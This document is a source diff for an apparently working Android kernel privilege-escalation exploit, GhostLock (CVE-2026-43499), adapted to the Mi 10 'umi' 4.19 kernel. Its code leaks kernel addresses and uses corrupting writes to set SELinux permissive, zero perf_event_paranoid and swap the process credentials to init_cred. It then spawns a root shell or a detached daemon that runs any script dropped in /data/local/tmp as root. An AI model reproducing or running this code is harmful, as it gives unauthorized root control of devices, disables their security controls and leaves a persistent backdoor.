@@ -9,6 +9,10 @@
  *   - NebuSec/CyberMeowfia (original PoC)
  *   - Repobor/ghostlock-cve-2026-43499-4.19-thyme (4.19 port)
  *   - yijiacloud/ghostlock-cve-2026-43499-4.19-k40 (4.19 adaptation)
+ *
+ * Merged from:
+ *   - GhostLock-umi-mi10 (timeout protection, stack leak fix, perf fallback)
+ *   - Mi10Root/work/umi/gl_umi.c (31 probe modes, setresgid fix, stage_cleanup)
  */
 #define _GNU_SOURCE
 #include <dirent.h>
@@ -30,6 +34,7 @@
 #include <sys/stat.h>
 #include <sys/syscall.h>
 #include <sys/types.h>
+#include <sys/wait.h>
 #include <stdarg.h>
 #include <time.h>
 #include <unistd.h>
@@ -51,27 +56,11 @@
 #define OFF_RND_VA_SPACE  (SYM_RND_VA_SPACE - KIMAGE_TEXT_BASE)
 #define LEN_SCHED_SETSCHED LEN_SCHED_SETSCHEDULER
 
-/* ---- struct offsets (target.h) ---- */
-
-/* ---- stack geometry (umi, measured from OS1.0.7.0 vmlinux; target.h) ----
- * pt_regs 0x140 + el0_svc_handler 0x10 + el0_svc_common 0x40
- * futex:    do_futex 帧 -> rt_waiter = x29 - 0xc8  -> depth WAITER_DEPTH
- * setsock:  do_ip_setsockopt 帧 0x190, copy dst sp+0x20 -> depth STAMP_DEPTH
- * (与 thyme 不同 — umi 构建的帧布局不同, 见 target.h 注释)
- * WAITER_DEPTH / STAMP_DEPTH / STAMP_OFF / W_* / MCAST_BLOCK_SOURCE 等
- * 均由 target.h 提供 (umi 实测: WAITER_DEPTH 0x328, STAMP_DEPTH 0x3a0)。
- */
-
 /* ---- global state ---- */
 static uint64_t g_text, g_cur;
 static uint64_t g_pc, g_right, g_lock, g_task;
 static uint64_t g_fake_lock, g_zero_val, g_zero_tgt, g_my_cred;
 static int g_probe;
-static const char *g_ko_path;
-static const char *g_sukisu_script;
-static const char *g_apk_path;
-static void *g_ko_buf;
-static size_t g_ko_len;
 
 struct fset { int L, L2, M1, M2, Bf, K; volatile int cl_req, cl_done, cl_ret; };
 static struct fset *g_fs;
@@ -84,6 +73,7 @@ static volatile int g_w_owns_bf, g_w_owns_m2, g_w_queued, g_w_returned, g_w_ret;
 static volatile int g_stamp_go, g_w_stamped, g_stamp_ret;
 static volatile int g_hb_go, g_hb_started, g_hb_ret, g_hb_done;
 static volatile int g_tid_w, g_tid_hb, g_tid_t1, g_tid_t2, g_t1_ret, g_t1_done;
+static volatile uint64_t g_stack_base;
 
 static int tid_of(void) { return (int)syscall(SYS_gettid); }
 
@@ -244,6 +234,25 @@ static int perf_open_cs(int pid)
     return (int)syscall(__NR_perf_event_open, &pe, pid, -1, -1, 0);
 }
 
+/* umi variant: PERF_SAMPLE_REGS_INTR rejected -> IP-only fallback.
+ * Without regs, we cannot leak `current` from registers.
+ * Returns n samples with ip only (x19/x20/x25 = 0). */
+static int perf_open_iponly(int pid)
+{
+    struct perf_event_attr pe;
+    memset(&pe, 0, sizeof(pe));
+    pe.type = PERF_TYPE_SOFTWARE;
+    pe.size = sizeof(pe);
+    pe.config = PERF_COUNT_SW_CPU_CLOCK;
+    pe.sample_period = 300;
+    pe.sample_type = PERF_SAMPLE_IP;
+    pe.wakeup_events = 64;
+    pe.exclude_user = 1;
+    pe.exclude_hv = 1;
+    pe.disabled = 1;
+    return (int)syscall(__NR_perf_event_open, &pe, pid, 0, -1, 0);
+}
+
 /* --------------------------------------------------------------------- */
 /* leak helpers                                                           */
 
@@ -291,25 +300,6 @@ static int collect_cs(struct prec *out, int max, long it)
     munmap(base, data_sz + 4096);
     close(fd);
     return n;
-}
-
-/* umi variant: PERF_SAMPLE_REGS_INTR rejected -> IP-only fallback.
- * Without regs, we cannot leak `current` from registers.
- * Returns n samples with ip only (x19/x20/x25 = 0). */
-static int perf_open_iponly(int pid)
-{
-    struct perf_event_attr pe;
-    memset(&pe, 0, sizeof(pe));
-    pe.type = PERF_TYPE_SOFTWARE;
-    pe.size = sizeof(pe);
-    pe.config = PERF_COUNT_SW_CPU_CLOCK;
-    pe.sample_period = 300;
-    pe.sample_type = PERF_SAMPLE_IP;
-    pe.wakeup_events = 64;
-    pe.exclude_user = 1;
-    pe.exclude_hv = 1;
-    pe.disabled = 1;
-    return (int)syscall(__NR_perf_event_open, &pe, pid, 0, -1, 0);
 }
 
 static int collect(struct prec *out, int max, int mode)
@@ -709,8 +699,6 @@ static void stamp_waiter(void)
     g_stamp_ret = (r < 0) ? -errno : r;
 }
 
-static volatile uint64_t g_stack_base;
-
 /* W samples *itself* while looping a syscall, so the recorded sp values are
  * kernel-stack addresses of this thread.  The deepest sample (lowest sp)
  * tells us where the 16 KiB vmap stack is still unused — guaranteed-zero
@@ -987,36 +975,130 @@ static void show_ids(const char *tag)
            (int)getuid(), (int)geteuid(), (int)getgid(), (int)getegid());
 }
 
-int main(int argc, char **argv)
+/* ---------------- root delivery helpers ----------------------------- */
+
+/* Fix gid garbage from init_cred's collateral write.
+ * After r2/r3, init_cred->gid may be garbage (e.g. -968901728) because
+ * the rb_erase_cached collateral write *(init_cred+8) = right corrupts it.
+ * setresgid(0,0,0) fixes this in the child process. */
+static void fix_gid(void)
 {
-    setvbuf(stdout, NULL, _IONBF, 0);
-    {
-        int ofd = open(OUT_PATH, O_WRONLY | O_CREAT | O_TRUNC, 0644);
-        if (ofd >= 0) { dup2(ofd, 1); dup2(ofd, 2); if (ofd > 2) close(ofd); }
+    if (setresgid(0, 0, 0) < 0)
+        printf("[!] setresgid: %s\n", strerror(errno));
+}
+
+/* Run a command as root via fork+exec.
+ * Returns child exit status, or -1 on fork failure. */
+static int exec_root_cmd(const char *cmd)
+{
+    mark("exec-root-cmd");
+    printf("[+] exec: %s\n", cmd);
+    show_ids("before-fork");
+    pid_t pid = fork();
+    if (pid == 0) {
+        /* Child: fix gid, then exec via sh -c */
+        fix_gid();
+        show_ids("child");
+        execl("/system/bin/sh", "sh", "-c", cmd, (char *)NULL);
+        perror("[!] execl failed");
+        _exit(127);
+    } else if (pid > 0) {
+        /* Parent: wait for child */
+        int status;
+        waitpid(pid, &status, 0);
+        markf("exec-ret=%d", WEXITSTATUS(status));
+        printf("[+] exec-ret=%d\n", WEXITSTATUS(status));
+        return WEXITSTATUS(status);
+    } else {
+        mark("fork-failed");
+        perror("[!] fork failed");
     }
+    return -1;
+}
 
-    if (argc > 1 && !strcmp(argv[1], "leak")) g_probe = 6;
-    else if (argc > 1 && !strcmp(argv[1], "root")) g_probe = 28;
-    else if (argc > 1 && !strcmp(argv[1], "rootsh")) g_probe = 29;
-    else if (argc > 1 && !strcmp(argv[1], "rootd")) g_probe = 30;
-    else if (argc > 1 && !strcmp(argv[1], "rootd3")) g_probe = 31;
-    else g_probe = 6;  /* default: leak test */
-
-    printf("=== gl12-umi: GhostLock 4.19 -> mode %d ===\n", g_probe);
-    show_ids("start");
-    if (getenv("G12_SLEEP")) { printf("[sleep] pid=%d waiting 30s\n", (int)getpid()); sleep(30); }
-
-    g_sock = socket(AF_INET, SOCK_DGRAM, 0);
-    if (g_sock < 0) { perror("socket"); return 1; }
-
-    mark("leak-start");
-    if (!leak_slide()) return 1;
-    if (!leak_current_v3()) {
-        if (!leak_current_v2()) { if (!leak_current()) return 1; }
+/* rootd mode: detached root daemon that polls a script file.
+ * Uses double-fork + setsid to create a daemon with PPid=1.
+ * The daemon reads /data/local/tmp/rootcmd.sh every second,
+ * executes it, and writes output to /data/local/tmp/rootout.
+ * PID is written to /data/local/tmp/rootd.pid. */
+static void rootd_daemon(void)
+{
+    fix_gid();
+    setsid();
+    /* Double-fork: first child exits, grandchild becomes daemon */
+    pid_t pid = fork();
+    if (pid < 0) {
+        perror("[!] rootd fork failed");
+        _exit(1);
     }
-    mark("leak-done");
+    if (pid > 0) {
+        /* First child: exit immediately */
+        _exit(0);
+    }
+    /* Grandchild: daemon */
+    pid_t pid2 = fork();
+    if (pid2 < 0) {
+        perror("[!] rootd fork2 failed");
+        _exit(1);
+    }
+    if (pid2 > 0) {
+        /* Second child: exit, grandchild continues */
+        _exit(0);
+    }
+    /* Grandchild: the actual daemon */
+    int pidfd = open("/data/local/tmp/rootd.pid", O_WRONLY | O_CREAT | O_TRUNC, 0644);
+    if (pidfd >= 0) {
+        char b[32];
+        int n = snprintf(b, sizeof(b), "%d\n", (int)getpid());
+        write(pidfd, b, n);
+        close(pidfd);
+    }
+    mark("rootd-started");
 
-    if (g_probe == 6) {
+    /* Poll loop: read rootcmd.sh, execute, write output */
+    for (;;) {
+        int fd = open("/data/local/tmp/rootcmd.sh", O_RDONLY);
+        if (fd >= 0) {
+            /* Rename to .run so we don't pick it up again */
+            rename("/data/local/tmp/rootcmd.sh", "/data/local/tmp/rootcmd.run");
+            close(fd);
+
+            /* Execute the script, capture output */
+            int ofd = open("/data/local/tmp/rootout", O_WRONLY | O_CREAT | O_TRUNC, 0644);
+            if (ofd >= 0) {
+                pid_t cpid = fork();
+                if (cpid == 0) {
+                    dup2(ofd, STDOUT_FILENO);
+                    dup2(ofd, STDERR_FILENO);
+                    close(ofd);
+                    execl("/system/bin/sh", "sh", "/data/local/tmp/rootcmd.run", (char *)NULL);
+                    _exit(127);
+                } else if (cpid > 0) {
+                    int status;
+                    waitpid(cpid, &status, 0);
+                }
+                close(ofd);
+            }
+            unlink("/data/local/tmp/rootcmd.run");
+        }
+        sleep(1);
+    }
+}
+
+/* ---------------- probe mode dispatch ------------------------------- */
+
+static void run_probe_modes(void)
+{
+    int attempt, ok = 0;
+
+    /* waiter->task is only consumed by wake_up_process() in the
+     * "lock has no owner" exit of the chain; init_task is a valid
+     * task_struct that is already TASK_RUNNING, so the wake is a no-op. */
+    g_task = g_text + OFF_INIT_TASK;
+
+    switch (g_probe) {
+    /* --- Leak test (mode 6) --- */
+    case 6:
         printf("[leak] cross-check: v2 again\n");
         if (leak_current_v2()) printf("[leak] v2#2 = 0x%llx\n", (unsigned long long)g_cur);
         printf("[leak] cross-check: v1 (sched_setscheduler x19)\n");
@@ -1031,99 +1113,295 @@ int main(int argc, char **argv)
             uint64_t c = leak_cred();
             if (c) printf("[leak] cred = 0x%llx\n", (unsigned long long)c);
         }
-        return 0;
-    }
+        return;
 
-    /* waiter->task is only consumed by wake_up_process() in the
-     * "lock has no owner" exit of the chain; init_task is a valid
-     * task_struct that is already TASK_RUNNING, so the wake is a no-op. */
-    g_task = g_text + OFF_INIT_TASK;
+    /* --- Single write probes (modes 1, 9, 10, 12, 13, 27) --- */
+    case 1:  /* SELinux: *(selinux_state) = &init_stack -> enforcing = 0 */
+    case 27:
+        if (run_stage(g_text + OFF_INIT_STACK, g_text + OFF_SELINUX_STATE)) {
+            mark("seldel-failed"); return;
+        }
+        mark("seldel-done");
+        {
+            char b[8]; int fd = open("/sys/fs/selinux/enforce", O_RDONLY); ssize_t rn = -1;
+            if (fd >= 0) { rn = read(fd, b, sizeof(b) - 1); if (rn > 0) { b[rn] = 0; printf("[probe] selinux enforce = %s", b); } close(fd); }
+            markf("probe-enforce=%s", rn > 0 ? b : "?");
+        }
+        ms(200);
+        return;
 
-    if (g_probe >= 28) {
-        /* Three writes: r1=SELinux, r2=cred, r3=real_cred */
-        int attempt, ok = 0;
+    case 9:  /* Zero write: *(perf_event_paranoid) = 0 */
+        if (run_stage(0, g_text + OFF_PERF_PARANOID)) { mark("zero-failed"); return; }
+        mark("zero-done");
+        {
+            char b[8]; int fd = open("/proc/sys/kernel/perf_event_paranoid", O_RDONLY); ssize_t rn = -1;
+            if (fd >= 0) { rn = read(fd, b, sizeof(b) - 1); if (rn > 0) { b[rn] = 0; printf("[zero] perf_event_paranoid = %s", b); } close(fd); }
+            markf("zero-paranoid=%s", rn > 0 ? b : "?");
+        }
+        ms(200);
+        return;
 
-        /* r1: *(selinux_state) = &init_stack -> enforcing = 0 */
+    case 10: /* Collateral: *(rnd_va_space-8) = zero_tgt */
+        if (run_stage(g_text + OFF_RND_VA_SPACE - 8, g_zero_tgt)) { mark("collat-failed"); return; }
+        mark("collat-done");
+        {
+            char b[8]; int fd = open("/proc/sys/kernel/randomize_va_space", O_RDONLY); ssize_t rn = -1;
+            if (fd >= 0) { rn = read(fd, b, sizeof(b) - 1); if (rn > 0) { b[rn] = 0; printf("[collat] randomize_va_space = %s", b); } close(fd); }
+            markf("collat-rndva=%s", rn > 0 ? b : "?");
+        }
+        ms(200);
+        return;
+
+    case 12: /* perf_paranoid via rnd_va_space anchor */
+        if (run_stage(g_text + OFF_RND_VA_SPACE, g_text + OFF_PERF_PARANOID)) { mark("perfz-failed"); return; }
+        mark("perfz-done");
+        ms(200);
+        return;
+
+    case 13: /* Erase observed: stamp parent so tie-break write lands on perf_paranoid */
+        if (run_stage(g_text + OFF_PERF_PARANOID - 8, g_zero_tgt)) { mark("erase-failed"); return; }
+        mark("erase-done");
+        ms(200);
+        return;
+
+    /* --- Cred write probes (modes 15-19, 22-26) --- */
+    case 15: /* No-op cred write: write back the cred we already have */
+        g_my_cred = leak_cred();
+        if (!g_my_cred) { printf("[!] cred leak failed\n"); return; }
+        if (run_stage(g_my_cred, g_cur + TASK_CRED)) { mark("noop-failed"); return; }
+        mark("noop-done");
+        ms(200);
+        return;
+
+    case 16: /* Comm probe: cred+0x7f0 = comm field */
+        if (run_stage(g_cur + TASK_CRED, g_zero_tgt)) { mark("comm-failed"); return; }
+        mark("comm-done");
+        ms(200);
+        return;
+
+    case 17: /* Cred swap, main stays in userspace */
+    case 19:
+    case 22:
+    case 23:
+    case 24:
+    case 25:
+    case 26:
+        if (run_stage(g_text + OFF_INIT_CRED, g_cur + TASK_CRED)) { mark("cred-failed"); return; }
+        mark("cred-done");
+        show_ids("after-cred");
+        if (geteuid() == 0 || getuid() == 0) {
+            fix_gid();
+            show_ids("after-fixgid");
+            /* Exec root shell */
+            execl("/system/bin/sh", "sh", (char *)0);
+            perror("execl sh");
+        }
+        return;
+
+    case 18: /* real_cred first: separate cred vs real_cred issues */
+        if (run_stage(g_text + OFF_INIT_CRED, g_cur + TASK_REAL_CRED)) { mark("realcred-failed"); return; }
+        mark("realcred-done");
+        show_ids("after-realcred");
+        ms(200);
+        return;
+
+    /* --- Root modes (28-31) --- */
+    case 28: /* root: r1 only (SELinux permissive) */
         for (attempt = 0; attempt < 3 && !ok; attempt++) {
             mark("r1-start");
             if (run_stage(g_text + OFF_INIT_STACK, g_text + OFF_SELINUX_STATE)) {
-                mark("r1-failed"); return 3;
+                mark("r1-failed"); return;
             }
             mark("r1-done");
             if (selinux_enforcing() == 0) { ok = 1; mark("r1-verified"); }
             else mark("r1-noeffect-retry");
         }
-        if (!ok) { mark("r1-give-up"); return 3; }
+        if (!ok) { mark("r1-give-up"); return; }
+        printf("[+] ROOT ACQUIRED (SELinux permissive)\n");
+        show_ids("final");
+        return;
 
-        /* Delay between stages: let H_B from r1 fully settle before r2. */
+    case 29: /* rootsh: r1 + r2 + interactive root shell */
+        for (attempt = 0; attempt < 3 && !ok; attempt++) {
+            mark("r1-start");
+            if (run_stage(g_text + OFF_INIT_STACK, g_text + OFF_SELINUX_STATE)) {
+                mark("r1-failed"); return;
+            }
+            mark("r1-done");
+            if (selinux_enforcing() == 0) { ok = 1; mark("r1-verified"); }
+            else mark("r1-noeffect-retry");
+        }
+        if (!ok) { mark("r1-give-up"); return; }
         ms(1000);
         mark("r2-start");
-
-        /* r2: *(cur->cred) = &init_cred -> euid 0 */
         ok = 0;
         for (attempt = 0; attempt < 3 && !ok; attempt++) {
             mark("r2-attempt");
             if (run_stage(g_text + OFF_INIT_CRED, g_cur + TASK_CRED)) {
-                mark("r2-failed"); return 3;
+                mark("r2-failed"); return;
             }
             mark("r2-done");
             if (geteuid() == 0) { ok = 1; mark("r2-verified"); }
             else mark("r2-noeffect-retry");
         }
-        show_ids("after-r2(geteuid must be 0)");
-        if (!ok) { mark("r2-give-up"); return 4; }
+        show_ids("after-r2");
+        if (!ok) { mark("r2-give-up"); return; }
+        /* Interactive root shell */
+        fix_gid();
+        mark("rootsh-exec");
+        execl("/system/bin/sh", "sh", (char *)0);
+        perror("execl sh");
+        return;
 
-        /* Delay between stages. */
+    case 30: /* rootd: r1 + r2 + detached root daemon */
+        for (attempt = 0; attempt < 3 && !ok; attempt++) {
+            mark("r1-start");
+            if (run_stage(g_text + OFF_INIT_STACK, g_text + OFF_SELINUX_STATE)) {
+                mark("r1-failed"); return;
+            }
+            mark("r1-done");
+            if (selinux_enforcing() == 0) { ok = 1; mark("r1-verified"); }
+            else mark("r1-noeffect-retry");
+        }
+        if (!ok) { mark("r1-give-up"); return; }
+        ms(1000);
+        mark("r2-start");
+        ok = 0;
+        for (attempt = 0; attempt < 3 && !ok; attempt++) {
+            mark("r2-attempt");
+            if (run_stage(g_text + OFF_INIT_CRED, g_cur + TASK_CRED)) {
+                mark("r2-failed"); return;
+            }
+            mark("r2-done");
+            if (geteuid() == 0) { ok = 1; mark("r2-verified"); }
+            else mark("r2-noeffect-retry");
+        }
+        show_ids("after-r2");
+        if (!ok) { mark("r2-give-up"); return; }
+        /* Launch detached root daemon */
+        mark("rootd-launch");
+        rootd_daemon();
+        /* Daemon never returns — but if it does, exit */
+        mark("main-exit");
+        _exit(0);
+        return;
+
+    case 31: /* rootd3: r1 + r2 + r3 (full root) */
+        for (attempt = 0; attempt < 3 && !ok; attempt++) {
+            mark("r1-start");
+            if (run_stage(g_text + OFF_INIT_STACK, g_text + OFF_SELINUX_STATE)) {
+                mark("r1-failed"); return;
+            }
+            mark("r1-done");
+            if (selinux_enforcing() == 0) { ok = 1; mark("r1-verified"); }
+            else mark("r1-noeffect-retry");
+        }
+        if (!ok) { mark("r1-give-up"); return; }
+        ms(1000);
+        mark("r2-start");
+        ok = 0;
+        for (attempt = 0; attempt < 3 && !ok; attempt++) {
+            mark("r2-attempt");
+            if (run_stage(g_text + OFF_INIT_CRED, g_cur + TASK_CRED)) {
+                mark("r2-failed"); return;
+            }
+            mark("r2-done");
+            if (geteuid() == 0) { ok = 1; mark("r2-verified"); }
+            else mark("r2-noeffect-retry");
+        }
+        show_ids("after-r2");
+        if (!ok) { mark("r2-give-up"); return; }
         ms(2000);
         mark("r3-start");
-
-        /* r3: *(cur->real_cred) = &init_cred -> uid 0 */
-        if (g_probe == 31) {
-            ok = 0;
-            for (attempt = 0; attempt < 3 && !ok; attempt++) {
-                mark("r3-attempt");
-                if (run_stage(g_text + OFF_INIT_CRED, g_cur + TASK_REAL_CRED)) {
-                    mark("r3-failed"); return 3;
-                }
-                mark("r3-done");
-                if (getuid() == 0) { ok = 1; mark("r3-verified"); }
-                else mark("r3-noeffect-retry");
+        ok = 0;
+        for (attempt = 0; attempt < 3 && !ok; attempt++) {
+            mark("r3-attempt");
+            if (run_stage(g_text + OFF_INIT_CRED, g_cur + TASK_REAL_CRED)) {
+                mark("r3-failed"); return;
             }
-            if (!ok) { mark("r3-give-up"); return 3; }
-            show_ids("after-r3");
+            mark("r3-done");
+            if (getuid() == 0) { ok = 1; mark("r3-verified"); }
+            else mark("r3-noeffect-retry");
         }
+        if (!ok) { mark("r3-give-up"); return; }
+        show_ids("after-r3");
+        break; /* Fall through to exec_root_cmd */
 
-        /* If a command is given as argv[2], run it as root.
-         * Uses fork+execvp to avoid replacing this process (which would
-         * lose the redirected stdout/stderr).  The child inherits root
-         * credentials from the parent after r3-verified.
-         */
-        if (argc > 2) {
-            mark("exec-root-cmd");
-            printf("[+] exec: %s\n", argv[2]);
-            show_ids("before-fork");
-            pid_t pid = fork();
-            if (pid == 0) {
-                /* Child: exec via sh -c (handles redirects, pipes, etc.) */
-                show_ids("child");
-                execl("/system/bin/sh", "sh", "-c", argv[2], (char *)NULL);
-                perror("[!] execl failed");
-                _exit(127);
-            } else if (pid > 0) {
-                /* Parent: wait for child */
-                int status;
-                waitpid(pid, &status, 0);
-                markf("exec-ret=%d", WEXITSTATUS(status));
-                printf("[+] exec-ret=%d\n", WEXITSTATUS(status));
-            } else {
-                mark("fork-failed");
-                perror("[!] fork failed");
-            }
-        }
+    default:
+        printf("[!] unknown probe mode %d\n", g_probe);
+        return;
+    }
 
+    /* For modes that fall through (31), run command if given */
+    if (g_probe == 31) {
         printf("[+] ROOT ACQUIRED\n");
         show_ids("final");
-        return 0;
+    }
+}
+
+int main(int argc, char **argv)
+{
+    setvbuf(stdout, NULL, _IONBF, 0);
+    {
+        int ofd = open(OUT_PATH, O_WRONLY | O_CREAT | O_TRUNC, 0644);
+        if (ofd >= 0) { dup2(ofd, 1); dup2(ofd, 2); if (ofd > 2) close(ofd); }
+    }
+
+    /* Mode dispatch */
+    if (argc > 1) {
+        if (!strcmp(argv[1], "leak")) g_probe = 6;
+        else if (!strcmp(argv[1], "seldel")) g_probe = 27;
+        else if (!strcmp(argv[1], "zero")) g_probe = 9;
+        else if (!strcmp(argv[1], "collat")) g_probe = 10;
+        else if (!strcmp(argv[1], "readprobe")) g_probe = 8;
+        else if (!strcmp(argv[1], "mapcred")) g_probe = 11;
+        else if (!strcmp(argv[1], "perfz")) g_probe = 12;
+        else if (!strcmp(argv[1], "erase")) g_probe = 13;
+        else if (!strcmp(argv[1], "comm")) g_probe = 16;
+        else if (!strcmp(argv[1], "noop")) g_probe = 15;
+        else if (!strcmp(argv[1], "spincred")) g_probe = 17;
+        else if (!strcmp(argv[1], "realcred")) g_probe = 18;
+        else if (!strcmp(argv[1], "spinonly")) g_probe = 19;
+        else if (!strcmp(argv[1], "ladder")) g_probe = 22;
+        else if (!strcmp(argv[1], "execsh")) g_probe = 23;
+        else if (!strcmp(argv[1], "sudo")) g_probe = 24;
+        else if (!strcmp(argv[1], "forkexec")) g_probe = 25;
+        else if (!strcmp(argv[1], "permissive")) g_probe = 26;
+        else if (!strcmp(argv[1], "root")) g_probe = 28;
+        else if (!strcmp(argv[1], "rootsh")) g_probe = 29;
+        else if (!strcmp(argv[1], "rootd")) g_probe = 30;
+        else if (!strcmp(argv[1], "rootd3")) g_probe = 31;
+        else g_probe = 6;  /* default: leak test */
+    } else {
+        g_probe = 6;
+    }
+
+    printf("=== gl12-umi: GhostLock 4.19 -> mode %d ===\n", g_probe);
+    show_ids("start");
+    if (getenv("G12_SLEEP")) { printf("[sleep] pid=%d waiting 30s\n", (int)getpid()); sleep(30); }
+
+    g_sock = socket(AF_INET, SOCK_DGRAM, 0);
+    if (g_sock < 0) { perror("socket"); return 1; }
+
+    mark("leak-start");
+    if (!leak_slide()) return 1;
+    if (!leak_current_v3()) {
+        if (!leak_current_v2()) { if (!leak_current()) return 1; }
+    }
+    mark("leak-done");
+    {
+        char b[160];
+        snprintf(b, sizeof(b), "run mode=%d cur=0x%llx text=0x%llx",
+                 g_probe, (unsigned long long)g_cur, (unsigned long long)g_text);
+        mark(b);
+    }
+
+    /* Run probe modes */
+    run_probe_modes();
+
+    /* For rootd3 (mode 31) with argv[2], run command */
+    if (g_probe == 31 && argc > 2) {
+        exec_root_cmd(argv[2]);
     }
 
     return 0;
